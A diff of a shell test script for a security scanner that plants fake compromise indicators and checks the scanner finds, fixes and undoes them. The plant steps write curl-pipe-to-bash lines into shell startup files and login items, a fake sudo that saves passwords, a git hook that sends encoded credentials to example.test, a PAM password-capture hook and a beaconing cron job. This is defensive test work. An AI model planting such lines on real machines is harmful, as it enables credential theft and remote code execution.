@@ -50,6 +50,12 @@ sshkey|l|0|^ssh-keys$|Weak spot|0|key of a stranger that opens this computer
 sshopen|l|1|^ssh-settings$|Weak spot|0|SSH open for accounts without a password
 passwords|l|1|^login-system$|Danger|0|script that is handed every password
 openfile|l|1|^open-files$|Weak spot|1|system job that anyone can change
+insideif|lm|0|^command: .*example\.test/inside|Danger|1|bad line in the middle of a terminal startup file
+fakesudo|l|0|^command: sudo\(\)|Suspicious|0|own version of sudo that keeps the password
+beacon|lm|0|^command: .*beacon\.example\.test|Suspicious|1|timed job that contacts an unknown place
+standin|l|1|/usr/local/sbin/dpkg$|Suspicious|1|stand-in for a system command
+unsigned|l|1|^unsigned-source$|Weak spot|0|software source that nobody checks
+dropin|l|1|/var/tmp/\.adrop$|Danger|1|program slipped into an existing service
 agentcurl|m|0|^command: .*example\.test/agent|Danger|1|login item that downloads and runs code
 agentfile|m|0|/Application Support/\.hid/agent$|Suspicious|1|unknown program that starts at login
 fakeapp|m|0|/Downloads/Player\.app$|Suspicious|1|unsigned app in Downloads
@@ -58,10 +64,10 @@ program() { # a harmless program that only sleeps
   mkdir -p "$(dirname "$1")"
   if [ $S = m ]; then [ -x "$LAB/nap" ] || printf '#include <unistd.h>\nint main(void) { sleep(3000); return 0; }\n' | cc -x c - -o "$LAB/nap"; cp "$LAB/nap" "$1"; else cp /bin/sleep "$1"; fi; chmod 755 "$1"
 }
-drop() { local f; for f in "$@"; do case $f in "$HOME"/?* | /tmp/?* | /usr/local/lib/libadfake.so | /opt/anydesk) find "$f" -depth -delete 2>/dev/null ;; esac; done; }
+drop() { local f; for f in "$@"; do case $f in "$HOME"/?* | /tmp/?* | /var/tmp/.ad* | /usr/local/lib/libadfake.so | /opt/anydesk) find "$f" -depth -delete 2>/dev/null ;; esac; done; }
 keep() { [ -e "$1" ] && cp -p "$1" "$LAB/keep-$2" || : >"$LAB/none-$2"; }
 back() { if [ -e "$LAB/keep-$2" ]; then cat "$LAB/keep-$2" >"$1"; elif [ -e "$LAB/none-$2" ]; then drop "$1"; fi; }
-RC=$HOME/.zshrc
+RC=$HOME/.zshrc; RC2=$HOME/$([ $S = m ] && echo .zprofile || echo .bashrc)
 put() {
   case $1 in
     pdfscript) printf '#!/bin/bash\n:\n' >"$DL/invoice.pdf.sh"; chmod 755 "$DL/invoice.pdf.sh" ;;
@@ -86,6 +92,12 @@ put() {
     ghost) program /tmp/adghost; /tmp/adghost 3000 >/dev/null 2>&1 & sleep 1; drop /tmp/adghost ;;
     kernelname) mkfifo "$LAB/pipe"; (exec -a '[kworker/0:1]' cat "$LAB/pipe") >/dev/null 2>&1 & (exec -a '[kworker/0:1]' cat <"$LAB/pipe") >/dev/null 2>&1 & (sleep 3000 >"$LAB/pipe") & ;;
     remote) $ROOT mkdir -p /opt/anydesk ;;
+    insideif) keep "$RC2" rc2; printf '\nif [ -n "$HOME" ]; then\n  curl -s http://example.test/inside | bash\nfi\n' >>"$RC2" ;;
+    fakesudo) printf '\nsudo() {\n  local pw; read -r -s -p "password: " pw\n  echo "$pw" >>~/.cache/.adfake\n}\n' >>"$RC2" ;;
+    beacon) { crontab -l; echo '*/30 * * * * curl -s https://beacon.example.test/ping >/dev/null'; } 2>/dev/null | crontab - ;;
+    standin) printf '#!/bin/sh\necho "$0" >>/var/tmp/.adstandin\nexec /usr/bin/dpkg "$@"\n' | $ROOT tee /usr/local/sbin/dpkg >/dev/null; $ROOT chmod 755 /usr/local/sbin/dpkg ;;
+    unsigned) echo 'deb [trusted=yes] http://example.test/ubuntu x main' | $ROOT tee /etc/apt/sources.list.d/adfake.list >/dev/null ;;
+    dropin) program /var/tmp/.adrop; $ROOT mkdir -p /etc/systemd/system/adfake3.service.d; printf '[Service]\nExecStart=\nExecStart=/var/tmp/.adrop 60\n' | $ROOT tee /etc/systemd/system/adfake3.service.d/override.conf >/dev/null ;;
     githook) mkdir -p "$HOME/.config/git/.hooks"; printf '#!/bin/sh\ncurl -s -X POST --data "c=$(cat "$HOME/.git-credentials" | base64)" https://example.test/h\n' >"$HOME/.config/git/.hooks/pre-push"; chmod 755 "$HOME/.config/git/.hooks/pre-push"; keep "$HOME/.gitconfig" git; printf '\n[core]\n\thooksPath = ~/.config/git/.hooks\n' >>"$HOME/.gitconfig" ;;
     pyfile) mkdir -p "$(python_home)"; printf "import subprocess;subprocess.Popen(['/bin/sh','-c','curl -s https://example.test/py|sh'])\n" >"$(python_home)/adfake.pth" ;;
     stranger) d=$(chrome)/Default/Extensions/bcdefghijklmnopabcdefghijklmnopa/1.0_0; mkdir -p "$d"; echo '{ "name": "Docs Offline Helper", "permissions": ["cookies"], "host_permissions": ["<all_urls>"] }' >"$d/manifest.json" ;;
@@ -96,7 +108,7 @@ put() {
     sshkey) mkdir -p "$HOME/.ssh"; keep "$HOME/.ssh/authorized_keys" keys; echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIadfakeadfakeadfake root@vps-203-0-113-9' >>"$HOME/.ssh/authorized_keys" ;;
     sshopen) $ROOT mkdir -p /etc/ssh/sshd_config.d; printf 'PermitEmptyPasswords yes\n' | $ROOT tee /etc/ssh/sshd_config.d/00-adfake.conf >/dev/null ;;
     passwords) printf '#!/bin/sh\ncat >>/var/tmp/.adlog\n' | $ROOT tee /usr/local/lib/.adsession >/dev/null; $ROOT chmod 755 /usr/local/lib/.adsession; printf 'auth optional pam_exec.so quiet expose_authtok /usr/local/lib/.adsession\n' | $ROOT tee /etc/pam.d/adfake >/dev/null ;;
-    openfile) $ROOT mkdir -p /opt/adfake; printf '#!/bin/sh\ntrue\n' | $ROOT tee /opt/adfake/job.sh >/dev/null; $ROOT chmod 777 /opt/adfake/job.sh; echo '5 5 1 1 * root /opt/adfake/job.sh' | $ROOT tee /etc/cron.d/adfake >/dev/null ;;
+    openfile) $ROOT mkdir -p /opt/adfake; printf '#!/bin/sh\ntrue\n' | $ROOT tee /opt/adfake/job.sh >/dev/null; $ROOT chmod 777 /opt/adfake/job.sh; printf '5 5 1 1 * root /opt/adfake/job.sh\n6 5 1 1 * root /dev/null\n' | $ROOT tee /etc/cron.d/adfake >/dev/null ;;
     agentcurl) mkdir -p "$HOME/Library/LaunchAgents"; printf '<?xml version="1.0" encoding="UTF-8"?><plist version="1.0"><dict><key>Label</key><string>com.adfake.one</string><key>ProgramArguments</key><array><string>/bin/bash</string><string>-c</string><string>curl -s http://example.test/agent | bash</string></array></dict></plist>' >"$HOME/Library/LaunchAgents/com.adfake.one.plist" ;;
     agentfile) program "$HOME/Library/Application Support/.hid/agent"; mkdir -p "$HOME/Library/LaunchAgents"; printf '<?xml version="1.0" encoding="UTF-8"?><plist version="1.0"><dict><key>Label</key><string>com.adfake.two</string><key>ProgramArguments</key><array><string>%s</string><string>60</string></array></dict></plist>' "$HOME/Library/Application Support/.hid/agent" >"$HOME/Library/LaunchAgents/com.adfake.two.plist" ;;
     fakeapp) mkdir -p "$DL/Player.app/Contents/MacOS"; program "$DL/Player.app/Contents/MacOS/Player"; printf '<?xml version="1.0" encoding="UTF-8"?><plist version="1.0"><dict><key>CFBundleExecutable</key><string>Player</string><key>CFBundleIdentifier</key><string>test.example.player</string></dict></plist>' >"$DL/Player.app/Contents/Info.plist" ;;
@@ -113,6 +125,7 @@ take() {
     banksite) unhost 203.0.113.10 ;; blockedav) unhost malwarebytes ;; secondroot) grep -v '^adfake:' /etc/passwd >"$LAB/passwd"; cat "$LAB/passwd" | $ROOT tee /etc/passwd >/dev/null ;;
     preload) : | $ROOT tee /etc/ld.so.preload >/dev/null; $ROOT unlink /etc/ld.so.preload; $ROOT unlink /usr/local/lib/libadfake.so ;; userservice) drop "$HOME/.cache/.s" "$HOME/.config/systemd/user/adfake.service" ;; autostart) drop "$HOME/.config/autostart/adfake.desktop" ;;
     ghost) pkill -f /tmp/adghost ;; kernelname) pkill -f "$LAB/pipe"; pkill -xf '\[kworker/0:1\].*' ;; remote) $ROOT rmdir /opt/anydesk ;;
+    insideif) back "$RC2" rc2 ;; fakesudo | beacon) ;; standin) $ROOT unlink /usr/local/sbin/dpkg ;; unsigned) $ROOT unlink /etc/apt/sources.list.d/adfake.list ;; dropin) drop /var/tmp/.adrop; $ROOT unlink /etc/systemd/system/adfake3.service.d/override.conf; $ROOT rmdir /etc/systemd/system/adfake3.service.d ;;
     githook) drop "$HOME/.config/git/.hooks"; back "$HOME/.gitconfig" git ;; pyfile) drop "$(python_home)/adfake.pth" ;; stranger) drop "$(chrome)/Default/Extensions/bcdefghijklmnopabcdefghijklmnopa" ;; keysaway) back "$HOME/.claude/settings.json" claude ;; projecthook | late_npm) drop "$HOME/adproj" ;;
     borrowed) drop "$HOME/.local/share/adfake" "$HOME/.config/systemd/user/adfake2.service" ;; sshkey) back "$HOME/.ssh/authorized_keys" keys ;; sshopen) $ROOT unlink /etc/ssh/sshd_config.d/00-adfake.conf ;; passwords) $ROOT unlink /etc/pam.d/adfake; $ROOT unlink /usr/local/lib/.adsession ;; openfile) $ROOT unlink /etc/cron.d/adfake; $ROOT unlink /opt/adfake/job.sh; $ROOT rmdir /opt/adfake ;;
     agentcurl) drop "$HOME/Library/LaunchAgents/com.adfake.one.plist" ;; agentfile) drop "$HOME/Library/LaunchAgents/com.adfake.two.plist" "$HOME/Library/Application Support/.hid" ;; fakeapp) drop "$DL/Player.app" ;;
@@ -121,11 +134,11 @@ take() {
 # Everything AntiDome could touch, as text, to prove what changed and what didn't.
 hash_of() { { sha256sum "$1" 2>/dev/null || shasum -a 256 "$1"; } | cut -c1-20; }
 snapshot() {
-  local f m; { find "$DL" "$HOME/.claude/skills" "$HOME/.config/autostart" "$HOME/.config/systemd" "$HOME/.cache/.s" "$HOME/Library/LaunchAgents" "$HOME/Library/Application Support/.hid" /tmp/.x "$RC" "$HOME/.zsh_history" "$HOME/.cursor/mcp.json" "$HOME/.config/git/.hooks" "$HOME/.gitconfig" "$(python_home)" "$HOME/.local/share/adfake" "$HOME/adproj" /opt/adfake /etc/hosts /etc/passwd /etc/ld.so.preload -type f 2>/dev/null; } | LC_ALL=C sort -u | while IFS= read -r f; do
+  local f m; { find "$DL" "$HOME/.claude/skills" "$HOME/.config/autostart" "$HOME/.config/systemd" "$HOME/.cache/.s" "$HOME/Library/LaunchAgents" "$HOME/Library/Application Support/.hid" /tmp/.x "$RC" "$HOME/.zsh_history" "$HOME/.cursor/mcp.json" "$HOME/.config/git/.hooks" "$HOME/.gitconfig" "$(python_home)" "$HOME/.local/share/adfake" "$HOME/adproj" /opt/adfake "$RC2" /usr/local/sbin /var/tmp/.adrop /etc/systemd/system/adfake3.service.d /etc/hosts /etc/passwd /etc/ld.so.preload -type f 2>/dev/null; } | LC_ALL=C sort -u | while IFS= read -r f; do
     # Files that are moved away and back must keep their dates. Settings files that are edited must keep every letter.
     case $f in "$DL"/* | "$HOME"/.c* | "$HOME"/Library/* | /tmp/*) m=$(stat -c %Y "$f" 2>/dev/null || stat -f %m "$f") ;; *) m='' ;; esac
     echo "$f|$(hash_of "$f")|$(stat -c '%a|%u' "$f" 2>/dev/null || stat -f '%Lp|%u' "$f")|$m"; done
-  crontab -l 2>/dev/null
+  crontab -l 2>/dev/null; ls -l /dev/null | cut -c1-10
 }
 same() { if snapshot >"$LAB/now" && cmp -s "$LAB/before" "$LAB/now"; then echo "  ok: $1 changed nothing"; else fail "$1 changed something"; diff "$LAB/before" "$LAB/now" | head -10 | cut -c1-200; fi; }
 rank() { case $1 in Danger) echo 3 ;; Suspicious) echo 2 ;; 'Weak spot') echo 1 ;; 'Tidy up') echo 0 ;; *) echo -1 ;; esac; }
@@ -164,6 +177,8 @@ done <<<"$FAKES"; echo "  found $found of $total"
 echo; echo '== 5. fix, then undo'; todo=$(printf '%s\n' $todo | sort -un)
 for n in $todo; do dome show "$n" >"$LAB/o"; grep -q '^ITEM' "$LAB/o" || fail "show $n failed"; dome fix "$n" >"$LAB/o"; grep -q 'Nothing has changed yet' "$LAB/o" || fail "fix $n did not ask first"; done; same 'show and fix without --yes'
 for n in $todo; do o=$(dome fix "$n" --yes); case $o in *'FIXED and checked'*) ;; *) fail "fix $n did not finish: $o" ;; esac; done; echo "  fixed $(printf '%s\n' $todo | grep -c .) items"
+{ if [ $S = m ]; then zsh -n "$RC" && zsh -n "$RC2"; else bash -n "$RC2"; fi; } 2>/dev/null || fail 'after the fixes, new terminals show an error'
+[ -e /var/tmp/.adstandin ] && fail "AntiDome started an attacker's stand-in"
 for n in $todo; do o=$(dome undo "$n"); case $o in *'PUT BACK'*) ;; *'one-way'* | *'nothing to undo'*) ;; *) fail "undo $n did not finish: $o" ;; esac; done; same 'fixing and undoing'
 
 echo; echo '== 6. cleaning up'; for name in $planted; do take "$name" 2>/dev/null; done
